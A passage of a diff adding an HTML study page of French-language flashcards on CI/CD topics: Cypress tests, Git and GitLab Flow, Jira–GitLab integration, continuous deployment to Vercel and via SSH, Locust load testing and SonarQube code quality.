+<strong>Automatiquement</strong>, via un job du <code>.gitlab-ci.yml</code> qui lance <code>npm test</code> / <code>npx cypress run</code> (ou <code>yarn test:api</code> dans la Real World App).</p></div>
+<div class="el-p"><p>Que se passe-t-il si un test Cypress échoue lors d’un push ?<br/>
+?<br/>
+Le <strong>job échoue</strong>, donc le <strong>pipeline est rouge</strong>. Sur une merge request avec « Le pipeline doit réussir », la <strong>fusion est bloquée</strong> tant que tous les tests ne passent pas. Les <strong>captures d’écran</strong> de l’échec sont conservées en artefacts si on les configure.</p></div>
+<div class="el-p"><p>À quoi sert Cypress aux développeurs ?<br/>
+?<br/>
+C’est un outil de <strong>test front-end</strong> pour applications web modernes : il permet d’écrire, lancer et déboguer des tests rapidement, avec des messages d’erreur lisibles. Contrairement à Selenium, il s’exécute <strong>dans le navigateur</strong>, ce qui le rend plus rapide et plus fiable.</p></div>
+<div class="el-p"><p>Comment écrit-on un test avec Cypress ?<br/>
+?<br/>
+Sans installer de serveur ni de driver : on crée un fichier de test et on utilise l’API Cypress (<code>cy.visit()</code>, <code>cy.get()</code>, <code>.click()</code>, <code>.should()</code>…), conçue pour être <strong>lisible</strong>. Un premier test peut passer en quelques minutes.</p></div>
+<div class="el-p"><p>Comment lance-t-on les tests Cypress ?<br/>
+?<br/>
+Depuis l’<strong>interface graphique</strong> (<code>cypress open</code>) : on voit les tests s’exécuter en temps réel, avec des messages d’erreur lisibles. En CI : <code>cypress run</code> en mode headless.</p></div>
+<div class="el-p"><p>Qu’est-ce que la « RWA » de Cypress et quels tests contient-elle ?<br/>
+?<br/>
+La <strong>Real World App</strong> est une application full stack qui illustre des scénarios de test <strong>réalistes</strong> avec Cypress : tests <strong>E2E</strong>, tests <strong>API</strong>, tests <strong>unitaires</strong>, tests de <strong>régression visuelle</strong>, le tout lancé dans un pipeline CI. C’est le projet de l’exercice <em>RealWorld Bank</em>.</p></div>
+<div class="el-div"><div class="callout note" data-callout="note"><div class="callout-title"><div class="callout-icon"></div><div class="callout-title-inner">Source</div></div><div class="callout-content">
+<p>Réponses de cette partie : documentation officielle <a href="https://docs.cypress.io/guides/overview/why-cypress" class="external external-link">Why Cypress<svg aria-hidden="true" class="external-icon" style="max-width:0.8em;max-height:0.8em;" viewBox="0 0 512 512"><path d="M320 0H288V64h32 82.7L201.4 265.4 178.7 288 224 333.3l22.6-22.6L448 109.3V192v32h64V192 32 0H480 320zM32 32H0V64 480v32H32 456h32V480 352 320H424v32 96H64V96h96 32V32H160 32z"></path></svg></a>.</p>
+</div></div></div>
+<div class="el-h2"><h2 id="6-git-et-gitlab-flow" data-heading="6. Git et GitLab Flow"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>6. Git et GitLab Flow<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#6-git-et-gitlab-flow" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h2></div>
+<div class="el-p"><p>Quelles sont les trois étapes pour partager un commit avec Git ?<br/>
+?<br/>
+On ajoute les fichiers à l’<strong>index</strong> (<code>git add</code>), on les <strong>commit</strong> dans le dépôt local (<code>git commit</code>), puis on les <strong>pousse</strong> vers le dépôt distant (<code>git push</code>). C’est le flux de base de Git, à ne pas confondre avec le modèle de branches <em>Git flow</em>.</p></div>
+<div class="el-p"><p>Dans quels cas ne peut-on pas utiliser le GitHub flow ?<br/>
+?<br/>
+Quand on <strong>ne peut pas déployer en production à chaque fusion</strong> d’une branche de fonctionnalité : calendrier de livraison imposé (ex. application iOS publiée seulement après validation de l’App Store) ou <strong>fenêtres de déploiement limitées</strong>.</p></div>
+<div class="el-p"><p>Qu’est-ce qu’une merge request / pull request ?<br/>
+?<br/>
+Une demande, faite dans l’outil de gestion Git (GitLab, GitHub, Bitbucket), de <strong>fusionner une branche de fonctionnalité dans la branche principale</strong>, que quelqu’un relit puis valide. <em>Pull request</em> : GitHub ; <em>merge request</em> : GitLab.</p></div>
+<div class="el-p"><p>Comment fermer automatiquement une issue liée à une merge request avec GitLab ?<br/>
+?<br/>
+Mentionner l’issue dans le <strong>message de commit ou la description</strong> avec un mot-clé comme <code>Closes</code> ou <code>Fixes</code> suivi du numéro (ex. <code>Closes #14</code>). GitLab ferme l’issue quand le code est fusionné dans la <strong>branche par défaut</strong>.</p></div>
+<div class="el-p"><p>Quelle commande lie un dépôt local à un dépôt distant ?<br/>
+?<br/>
+<code>git remote add origin &lt;URL></code>.</p></div>
+<div class="el-p"><p>Quelle commande supprime le lien <code>origin</code> ?<br/>
+?<br/>
+<code>git remote remove origin</code>, <strong>sans URL</strong> (le quiz en ajoute une à tort). L’historique local reste.</p></div>
+<div class="el-div"><div class="callout note" data-callout="note"><div class="callout-title"><div class="callout-icon"></div><div class="callout-title-inner">Source</div></div><div class="callout-content">
+<p>Réponses de cette partie : <a href="https://about.gitlab.com/topics/version-control/what-is-gitlab-flow/" class="external external-link">GitLab Flow<svg aria-hidden="true" class="external-icon" style="max-width:0.8em;max-height:0.8em;" viewBox="0 0 512 512"><path d="M320 0H288V64h32 82.7L201.4 265.4 178.7 288 224 333.3l22.6-22.6L448 109.3V192v32h64V192 32 0H480 320zM32 32H0V64 480v32H32 456h32V480 352 320H424v32 96H64V96h96 32V32H160 32z"></path></svg></a>.</p>
+</div></div></div>
+<div class="el-h2"><h2 id="7-jira-et-ticketing" data-heading="7. Jira et ticketing"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>7. Jira et ticketing<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#7-jira-et-ticketing" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h2></div>
+<div class="el-pre"><div class="mermaid-diagram"><button class="expand-button" aria-label="Expand mermaid diagram" data-view-component="true"><svg width="16" height="16" viewBox="0 0 16 16" fill="currentColor"><path d="M3.72 3.72a.75.75 0 011.06 1.06L2.56 7h10.88l-2.22-2.22a.75.75 0 011.06-1.06l3.5 3.5a.75.75 0 010 1.06l-3.5 3.5a.75.75 0 11-1.06-1.06l2.22-2.22H2.56l2.22 2.22a.75.75 0 11-1.06 1.06l-3.5-3.5a.75.75 0 010-1.06l3.5-3.5z"></path></svg></button><div class="mermaid" data-clipboard="&quot;flowchart LR\n  T[\&quot;Ticket Jira&lt;br/>JMG-1\&quot;] -->|\&quot;clé citée dans le commit / la MR\&quot;| C[\&quot;Commit GitLab&lt;br/>commentaire + lien dans le ticket\&quot;]\n  C --> M[\&quot;Merge request&lt;br/>Closes JMG-1\&quot;]\n  M -->|\&quot;merge sur main&lt;br/>(transition activée)\&quot;| D[\&quot;Ticket → Terminé\&quot;]&quot;">flowchart LR
+  T[&quot;Ticket Jira&lt;br/>JMG-1&quot;] -->|&quot;clé citée dans le commit / la MR&quot;| C[&quot;Commit GitLab&lt;br/>commentaire + lien dans le ticket&quot;]
+  C --> M[&quot;Merge request&lt;br/>Closes JMG-1&quot;]
+  M -->|&quot;merge sur main&lt;br/>(transition activée)&quot;| D[&quot;Ticket → Terminé&quot;]</div><div id="mermaid-container" role="dialog"><div id="mermaid-space"><div class="mermaid-content"></div></div></div></div></div>
+<div class="el-p"><p>Qu’est-ce que Jira ?<br/>
+?<br/>
+Un outil de <strong>ticketing</strong> : une plateforme centralisée pour gérer les tickets (demandes de maintenance, bugs, évolutions) d’un projet IT.</p></div>
+<div class="el-p"><p>Quel avantage offre la centralisation des tickets dans Jira ?<br/>
+?<br/>
+Une vue d’ensemble de toutes les demandes : meilleure visibilité, gestion des ressources et planification facilitées, suivi de la progression et communication plus simple avec les parties prenantes.</p></div>
+<div class="el-p"><p>Comment Jira permet-il la validation et la priorisation des tickets ?<br/>
+?<br/>
+Avec des <strong>flux de travail (workflows) personnalisés</strong> (étapes de validation) et des <strong>niveaux de priorité</strong> : seuls les tickets validés avancent, les plus urgents passent en premier.</p></div>
+<div class="el-p"><p>Comment Jira facilite-t-il le suivi des tickets ?<br/>
+?<br/>
+Un <strong>responsable</strong> et une <strong>échéance</strong> par ticket, plus des <strong>tableaux de bord</strong> personnalisables et des <strong>rapports</strong> (avancement, délais de résolution, performance de l’équipe).</p></div>
+<div class="el-p"><p>Comment Jira facilite-t-il la collaboration dans une équipe agile ?<br/>
+?<br/>
+Commentaires sur les tickets, notifications automatiques et mises à jour en temps réel : on discute et on résout directement sur le ticket.</p></div>
+<div class="el-p"><p>Comment Jira sert-il à gérer des projets agiles ?<br/>
+?<br/>
+Avec des tableaux <strong>Kanban</strong> et <strong>Scrum</strong>, la planification itérative, les <strong>sprints</strong>, le backlog, les stories et les points de travail.</p></div>
+<div class="el-p"><p>Comment Jira s’intègre-t-il à GitLab pour automatiser les tickets ?<br/>
+?<br/>
+En liant automatiquement les <strong>commits</strong> aux tickets : citer la clé (<code>JMG-1</code>, en <strong>majuscules</strong>) dans un commit ou une MR ajoute un commentaire + lien dans le ticket, ce qui donne une traçabilité complète du code. <code>Closes JMG-1</code> fait passer le ticket en <em>Terminé</em> au merge sur <code>main</code>, si la transition est activée dans l’intégration.</p></div>
+<div class="el-p"><p>Où écrit-on du JQL, et à quoi ça sert ?<br/>
+?<br/>
+Dans <em>Filtres → Afficher tous les tickets</em> (bascule Basique ↔ JQL), pas sur le board. Ça filtre les tickets comme un <code>WHERE</code> SQL, ex. <code>resolution = Done AND resolved >= -2w</code>.</p></div>
+<div class="el-p"><p>De quoi est composée une règle d’automatisation Jira ?<br/>
+?<br/>
+De <strong>Déclencheur</strong> (l’événement) → <strong>Condition</strong> (critères à remplir) → <strong>Action</strong> (ce qui se passe) : logique <em>if-then</em>.</p></div>
+<div class="el-p"><p>À quoi servent les smart values dans Jira Automation ?<br/>
+?<br/>
+Ce sont des variables dynamiques pour enrichir les règles : <code>{{issue.key}}</code>, <code>{{issue.summary}}</code>, <code>{{comment.body}}</code>, <code>{{now.plusDays(5)}}</code>.</p></div>
+<div class="el-p"><p>Pourquoi un commit « Closes JMG-1 » ne ferme-t-il pas toujours le ticket ?<br/>
+?<br/>
+La <strong>transition de statut n’est pas activée par défaut</strong> dans l’intégration GitLab (« Jira issue transitions »), et le commit doit arriver sur la branche <strong>main</strong> (au merge). De plus, l’intégration est <strong>par projet GitLab</strong> et le ticket doit <strong>exister</strong> avant le commit.</p></div>
+<div class="el-div"><div class="callout note" data-callout="note"><div class="callout-title"><div class="callout-icon"></div><div class="callout-title-inner">Source</div></div><div class="callout-content">
+<p>Réponses de cette partie : cours <em>Le ticketing avec Jira</em> et exercices 1 à 4 (<a href="../../09---gestion-de-projet--and--agile/récap/jira---ticketing--and--intégration-gitlab" class="internal internal-link" data-slug="09---gestion-de-projet--and--agile/récap/jira---ticketing--and--intégration-gitlab">Jira - Ticketing &amp; Intégration GitLab</a>).</p>
+</div></div></div>
+<div class="el-h2"><h2 id="8-déploiement-continu-cd" data-heading="8. Déploiement continu (CD)"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>8. Déploiement continu (CD)<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#8-déploiement-continu-cd" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h2></div>
+<div class="el-p"><p>Qu’est-ce que le déploiement continu ?<br/>
+?<br/>
+Chaque changement <strong>validé par les tests</strong> part <strong>automatiquement en production</strong>, sans intervention humaine. ≠ <strong>livraison continue</strong> : le code est prêt à partir, mais une personne déclenche la mise en production.</p></div>
+<div class="el-p"><p>Quelles sont les principales étapes du cycle de vie d’une application ?<br/>
+?<br/>
+<strong>Développement → intégration continue → tests automatisés → déploiement</strong>, puis <strong>maintenance</strong>.</p></div>
+<div class="el-p"><p>À quelle étape du cycle de vie ajoute-t-on des fonctionnalités et corrige-t-on les bugs ?<br/>
+?<br/>
+Le <strong>développement</strong>, avec Git pour suivre les modifications.</p></div>
+<div class="el-p"><p>Qu’est-ce que l’environnement de développement ?<br/>
+?<br/>
+Le <strong>poste du développeur</strong> (en local) : il y code, teste et valide ses changements avant de les intégrer à la branche principale.</p></div>
+<div class="el-p"><p>Qu’est-ce que l’environnement de test ?<br/>
+?<br/>
+Un environnement <strong>proche de la production</strong> (pré-production, <em>staging</em>) où l’on valide stabilité et qualité avant la mise en production.</p></div>
+<div class="el-p"><p>Qu’est-ce que l’environnement de production ?<br/>
+?<br/>
+Celui des <strong>utilisateurs finaux</strong> : chaque déploiement doit y minimiser les interruptions de service et préserver la stabilité.</p></div>
+<div class="el-p"><p>Quel est l’avantage d’un environnement de test dans le déploiement continu ?<br/>
+?<br/>
+Valider l’application <strong>dans des conditions proches de la production</strong> : moins d’erreurs et de pannes au moment de la mise en production.</p></div>
+<div class="el-p"><p>Qu’est-ce qu’un pipeline de déploiement ?<br/>
+?<br/>
+Une <strong>chaîne d’étapes automatisées</strong> (build, tests, pré-production, production), comme une chaîne d’usine : une étape ne démarre que si la précédente a réussi.</p></div>
+<div class="el-p"><p>Comment un pipeline de déploiement facilite-t-il le déploiement continu ?<br/>
+?<br/>
+Il automatise tout, de la compilation à la mise en production : <strong>mêmes étapes à chaque fois</strong>, donc un processus cohérent, reproductible et fiable (aucun oubli manuel).</p></div>
+<div class="el-p"><p>Quels outils permettent de décrire et d’exécuter un pipeline de déploiement continu ?<br/>
+?<br/>
+<strong>GitLab CI/CD</strong>, <strong>Jenkins</strong>, <strong>GitHub Actions</strong>, <strong>Azure Pipelines</strong>. Des hébergeurs (Vercel, Netlify…) intègrent leur propre CD, sans fichier de pipeline.</p></div>
+<div class="el-p"><p>Quel est l’intérêt d’un pipeline CI/CD ?<br/>
+?<br/>
+Mettre en production <strong>plus vite</strong>, garantir la <strong>qualité</strong> par les tests automatisés, et <strong>déployer souvent</strong> de façon fiable.</p></div>
+<div class="el-p"><p>Quel rôle joue GitLab CI/CD dans l’automatisation du déploiement ?<br/>
+?<br/>
+Une solution <strong>intégrée à GitLab</strong> : tests, build et déploiement décrits dans <strong>un seul <code>.gitlab-ci.yml</code></strong>, malgré son nom.</p></div>
+<div class="el-p"><p>Comment GitLab CI/CD facilite-t-il la collaboration entre développement, test et exploitation ?<br/>
+?<br/>
+Une <strong>plateforme commune</strong> : pipeline versionné avec le code, résultats de tests dans les merge requests, déploiements visibles par tous (<strong>Operate → Environments</strong>).</p></div>
+<div class="el-p"><p>Quel mot-clé GitLab CI/CD permet de n’exécuter un job que sur la branche <code>main</code> ?<br/>
+?<br/>
+<strong><code>rules</code></strong> : <code>rules: - if: $CI_COMMIT_BRANCH == &quot;main&quot;</code>. Condition évaluée à la création du pipeline : si elle est fausse, le job n’apparaît pas.</p></div>
+<div class="el-p"><p>Quels sont les principaux avantages de l’automatisation du déploiement continu ?<br/>
+?<br/>
+Livraisons <strong>plus rapides</strong>, <strong>moins d’erreurs humaines</strong>, meilleure qualité et plus de réactivité aux demandes des utilisateurs.</p></div>
+<div class="el-p"><p>Comment les tests automatisés contribuent-ils à la qualité en déploiement continu ?<br/>
+?<br/>
+Ils détectent vite <strong>erreurs et régressions</strong> : c’est ce qui rend <strong>sûrs</strong> des déploiements fréquents.</p></div>
+<div class="el-p"><p>Quels indicateurs (KPI) mesurent l’efficacité du déploiement continu ?<br/>
+?<br/>
+Les <strong>4 métriques DORA</strong> : <strong>fréquence de déploiement</strong>, <strong>délai</strong> entre commit et mise en production (<em>lead time</em>), <strong>taux d’échec</strong> des changements, <strong>temps de rétablissement</strong> après incident.</p></div>
+<div class="el-p"><p>Où stocker le token Vercel utilisé par un pipeline GitLab ?<br/>
+?<br/>
+Dans une <strong>variable CI/CD masquée</strong> (et protégée) du projet GitLab, <strong>jamais dans le dépôt</strong>. Le job l’utilise ainsi : <code>vercel deploy --prod --token &quot;$VERCEL_TOKEN&quot;</code>.</p></div>
+<div class="el-p"><p>Que crée Vercel quand on pousse une branche qui n’est pas la branche de production ?<br/>
+?<br/>
+Un <strong>déploiement Preview</strong> avec une <strong>URL temporaire</strong> ; la production ne bouge pas.</p></div>
+<div class="el-p"><p>Qu’est-ce que GitLab Pages ?<br/>
+?<br/>
+L’hébergement de <strong>sites statiques</strong> par GitLab, publiés depuis un job <code>pages</code> (<code>pages: true</code>, dossier <code>public/</code>).</p></div>
+<div class="el-p"><p>Qu’est-ce que Netlify ?<br/>
+?<br/>
+Un hébergeur cloud d’applications web, concurrent de Vercel : déploiement depuis Git, Preview par branche.</p></div>
+<div class="el-p"><p>Pourquoi interdire le push direct sur une branche <code>prod</code> reliée à un pipeline de mise en production ?<br/>
+?<br/>
+Pour que rien n’arrive en production sans tests ni revue : branche <strong>protégée</strong>, changements par merge request.</p></div>
+<div class="el-p"><p>Où trouver les logs d’un site de production qui a planté ?<br/>
+?<br/>
+Chez l’hébergeur (logs Vercel, Netlify…) ou sur le serveur de production. Pas dans le pipeline, terminé depuis longtemps.</p></div>
+<div class="el-p"><p>Que fait un job <code>update-server</code> qui lance <code>ssh john@lacapsule.academy &quot;cd /var/www/ariane &amp;&amp; git pull origin main&quot;</code> ?<br/>
+?<br/>
+Il se connecte en SSH au serveur de production et y récupère la dernière version. À connaître : clé SSH en variable masquée, et ni build ni test côté serveur ; on préfère déployer un artefact construit et testé.</p></div>
+<div class="el-div"><div class="callout note" data-callout="note"><div class="callout-title"><div class="callout-icon"></div><div class="callout-title-inner">Source</div></div><div class="callout-content">
+<p>Réponses de cette partie : cours <a href="../../10---ci-cd/cours/cd---déploiement-continu" class="internal internal-link" data-slug="10---ci-cd/cours/cd---déploiement-continu">CD - Déploiement continu</a> et exercices <em>mystaticpage</em>, <em>pokedex</em> (<a href="../../10---ci-cd/récap/_recap-ci-cd#10-déploiement-continu-cd" class="internal internal-link alias" data-slug="10---ci-cd/récap/_recap-ci-cd">_Recap CI-CD > 10. Déploiement continu (CD)</a>).</p>
+</div></div></div>
+<div class="el-h2"><h2 id="9-tests-de-charge-locust" data-heading="9. Tests de charge (Locust)"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>9. Tests de charge (Locust)<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#9-tests-de-charge-locust" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h2></div>
+<div class="el-p"><p>À quoi sert un test de montée en charge ?<br/>
+?<br/>
+Simuler <strong>beaucoup d’utilisateurs simultanés</strong> pour mesurer débit et temps de réponse, et trouver les limites <strong>avant</strong> la production.</p></div>
+<div class="el-p"><p>Qu’est-ce que le seuil critique ?<br/>
+?<br/>
+Le point au-delà duquel les <strong>performances se dégradent</strong> (temps de réponse qui explose, puis erreurs) : la capacité réelle de l’application.</p></div>
+<div class="el-p"><p>Test de charge ou test de stress ?<br/>
+?<br/>
+<strong>Charge</strong> : tient-on le trafic <strong>attendu</strong> ? <strong>Stress</strong> : on monte <strong>jusqu’à la rupture</strong> pour trouver le seuil critique.</p></div>
+<div class="el-p"><p>Pourquoi simuler des utilisateurs plutôt que tester à la main ?<br/>
+?<br/>
+Pour reproduire des <strong>scénarios réels</strong>, en nombre, et mesurer <strong>temps de réponse, disponibilité et erreurs</strong> sous charge.</p></div>
+<div class="el-p"><p>Que gagne-t-on à anticiper les problèmes de charge ?<br/>
+?<br/>
+On corrige <strong>goulots d’étranglement, problèmes de scalabilité, fuites de mémoire</strong> avant que les utilisateurs ne les subissent.</p></div>
+<div class="el-p"><p>À quoi sert Locust, et comment le pilote-t-on ?<br/>
+?<br/>
+Outil open source : des utilisateurs simulés <strong>en Python</strong> (<code>locustfile.py</code>, <code>HttpUser</code>, <code>@task</code>). Pilotage par l’<strong>interface web</strong> (port 8089) ou en <strong>CLI</strong> (<code>--headless</code>).</p></div>
+<div class="el-p"><p>Quels paramètres règle-t-on dans un test Locust ?<br/>
+?<br/>
+Utilisateurs simultanés (<code>-u</code>), <strong>nouveaux utilisateurs par seconde</strong> (<code>-r</code>), <strong>durée</strong> (<code>-t</code>), cible (<code>-H</code>), et le <strong>scénario</strong> (<code>locustfile.py</code>).</p></div>
+<div class="el-p"><p>Comment analyser les résultats d’un test Locust ?<br/>
+?<br/>
+Interface web (onglets <em>Statistics</em>, <em>Charts</em>) ou résumé CLI (<code>--only-summary</code>), rapports <code>--html</code> / <code>--csv</code>. On lit <strong>RPS, échecs, médiane, p95</strong>.</p></div>
+<div class="el-p"><p>Comment intégrer Locust à GitLab CI/CD ?<br/>
+?<br/>
+Un <strong>job</strong> qui lance <code>locust --headless</code> contre l’application qui tourne (staging, avant la prod). Son <strong>code de sortie</strong> colore le job ; une MR peut être bloquée.</p></div>
+<div class="el-p"><p>Un job Locust échoue-t-il si l’application est lente ?<br/>
+?<br/>
+<strong>Non</strong> par défaut : seulement s’il y a <strong>des erreurs</strong> (tolérance zéro). Pour la lenteur, fixer <code>process_exit_code</code> dans le hook <code>quitting</code> (seuils p95 et taux d’erreur).</p></div>
+<div class="el-p"><p>Quand des tests de montée en charge sont-ils judicieux ?<br/>
+?<br/>
+Pour une application qui doit accueillir <strong>beaucoup de visiteurs</strong> ou des pics (soldes, inscriptions), avant la mise en production.</p></div>
+<div class="el-div"><div class="callout note" data-callout="note"><div class="callout-title"><div class="callout-icon"></div><div class="callout-title-inner">Source</div></div><div class="callout-content">
+<p>Réponses de cette partie : cours <a href="../../10---ci-cd/cours/tests-de-charge---locust" class="internal internal-link" data-slug="10---ci-cd/cours/tests-de-charge---locust">Tests de charge - Locust</a> ; cartes « Nouveautés » d’Alexandre (2026-11-16) fusionnées ici sans doublon. Cartes tirées des exercices : <span class="non-publiee" title="Note non publiée sur ce site">Flashcards CI-CD > Tests de charge : Flask + Locust</span>.</p>
+</div></div></div>
+<div class="el-hr"><hr/></div>
+<div class="el-h2"><h2 id="10-qualité-du-code-sonarqube" data-heading="10. Qualité du code (SonarQube)"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>10. Qualité du code (SonarQube)<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#10-qualité-du-code-sonarqube" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h2></div>
+<div class="el-p"><p>Qu’est-ce que la qualité du code, et pourquoi compte-t-elle ?<br/>
+?<br/>
+Un code <strong>fiable, sûr et facile à faire évoluer</strong>, conforme aux normes de l’équipe. Il réduit les bugs et rend la maintenance moins coûteuse. Un code propre n’est <strong>pas forcément plus rapide</strong> : la performance se mesure à part (tests de charge).</p></div>
+<div class="el-p"><p>Qu’est-ce qu’un bug caché ?<br/>
+?<br/>
+Un bug <strong>qui ne se voit pas tout de suite</strong> mais finira par provoquer un dysfonctionnement : variable possiblement <code>null</code> utilisée sans vérification, condition toujours vraie… Il vient d’une logique incorrecte ou de tests insuffisants. Dans SonarQube, il est classé en <strong>Reliability</strong>.</p></div>
+<div class="el-p"><p>Qu’est-ce que SonarQube ?<br/>
+?<br/>
+Un outil d’<strong>analyse statique</strong> du code : il lit le code <strong>sans l’exécuter</strong> et signale bugs, vulnérabilités et code smells. <strong>SonarQube Cloud</strong> (ex-SonarCloud) est la version hébergée par Sonar.</p></div>
+<div class="el-p"><p>Quel est l’intérêt de SonarQube dans le développement logiciel ?<br/>
+?<br/>
+Surveiller <strong>trois qualités</strong> du code : <strong>fiabilité</strong> (bugs), <strong>sécurité</strong> (vulnérabilités, hotspots) et <strong>maintenabilité</strong> (code smells), avec des métriques et un tableau de bord. La sécurité n’en est qu’une partie.</p></div>
+<div class="el-p"><p>Comment SonarQube aide-t-il à renforcer la sécurité du code ?<br/>
+?<br/>
+Il repère dans <strong>ton code</strong> les failles typiques (injections, secrets en clair, cryptographie faible, mauvaise gestion des droits) : c’est du <strong>SAST</strong>. Il signale aussi les <strong>Security Hotspots</strong>, à faire examiner par un humain. Les CVE des <strong>dépendances</strong> relèvent d’un autre type d’outil, l’analyse de composition (<strong>SCA</strong>, <em>à vérifier</em> : ce que l’offre Sonar actuelle couvre).</p></div>
+<div class="el-p"><p>Comment SonarQube récupère-t-il le code, et quel rôle joue Git ?<br/>
+?<br/>
+Le serveur ne va pas chercher le code : un <strong>scanner</strong> (<code>sonar-scanner</code>) lancé sur le poste ou dans la pipeline lit le code <strong>et son historique Git</strong> (<code>git blame</code>, d’où <code>GIT_DEPTH: &quot;0&quot;</code> en CI), puis <strong>envoie l’analyse</strong> au serveur. L’historique permet de distinguer le <em>New Code</em> de l’ancien. Le serveur peut aussi être relié à GitHub, GitLab ou Azure DevOps pour <strong>commenter les merge requests</strong>.</p></div>
+<div class="el-p"><p>Quel est l’avantage d’intégrer SonarQube dans un pipeline CI ?<br/>
+?<br/>
+Une analyse <strong>automatique à chaque push et à chaque MR</strong>, sans y penser : les problèmes sont signalés <strong>avant la fusion et la mise en production</strong>, et la Quality Gate peut bloquer la MR.</p></div>
+<div class="el-p"><p>Quelles métriques SonarQube fournit-il ?<br/>
+?<br/>
+Nombre de <strong>bugs</strong>, de <strong>vulnérabilités</strong>, de <strong>hotspots</strong> et de <strong>code smells</strong>, <strong>couverture des tests</strong> (seulement si on lui fournit un rapport, par exemple <code>lcov</code> : il n’exécute pas les tests), <strong>duplications</strong>, <strong>complexité</strong> (cyclomatique et cognitive) et <strong>dette technique</strong>.</p></div>
+<div class="el-p"><p>Quelle catégorie regroupe le code qui fonctionne mais sera difficile à maintenir ?<br/>
+?<br/>
+Les <strong>code smells</strong>, appelés <strong>Maintainability</strong> en mode MQR (le mode d’affichage récent, qui remplace Bugs / Vulnerabilities / Code Smells par Reliability / Security / Maintainability).</p></div>
+<div class="el-p"><p>Qu’est-ce qu’un Security Hotspot ?<br/>
+?<br/>
+Du <strong>code sensible</strong> (exécution de commandes, mot de passe, cryptographie…) qui n’est <strong>pas forcément une faille</strong> : <strong>un humain doit l’examiner</strong>, puis le marquer <em>Safe</em>, <em>Fixed</em> ou <em>Acknowledged</em>.</p></div>
+<div class="el-p"><p>Qu’est-ce que la Quality Gate, et que se passe-t-il si elle échoue ?<br/>
+?<br/>
+La liste des <strong>conditions que le nouveau code doit respecter</strong> (par défaut <em>Sonar way</em> : aucun nouveau problème, hotspots tous examinés, couverture et duplication dans les seuils). Si une condition échoue, le projet passe en <strong>Failed</strong> et l’équipe peut <strong>bloquer la merge request</strong>. Piège : sans <code>-Dsonar.qualitygate.wait=true</code>, le job CI reste vert même si la gate est <em>Failed</em>.</p></div>
+<div class="el-p"><p>Où ranger le token SonarCloud utilisé par la pipeline GitLab ?<br/>
+?<br/>
+Dans une <strong>variable CI/CD masquée</strong> du projet GitLab (<code>SONAR_TOKEN</code>), <strong>jamais dans le dépôt</strong>. Plutôt <strong>non <em>Protected</em></strong> : une variable protégée n’est pas transmise aux branches ordinaires, et l’analyse des MR échoue (token vide).</p></div>
+<div class="el-div"><div class="callout note" data-callout="note"><div class="callout-title"><div class="callout-icon"></div><div class="callout-title-inner">Source</div></div><div class="callout-content">
